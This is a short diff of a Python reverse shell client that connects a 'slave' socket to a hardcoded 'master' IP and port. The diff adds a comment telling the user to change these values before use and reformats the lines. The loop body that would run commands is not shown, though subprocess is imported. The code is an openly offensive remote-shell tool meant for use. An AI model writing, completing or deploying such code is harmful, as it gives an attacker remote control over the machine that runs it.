@@ -1,9 +1,11 @@
 import socket
 import subprocess
 
+# WARNING: This is a reverse shell client with hardcoded IP and port.
+# Change these values to the actual master IP and port before use.
 slave = socket.socket()
-host = "192.168.1.175" # This should be the master's IP
-port = 8080 # This should match the master's listening port
+host = "192.168.1.175"  # This should be the master's IP
+port = 8080  # This should match the master's listening port
 slave.connect((host, port))
 
 while True:
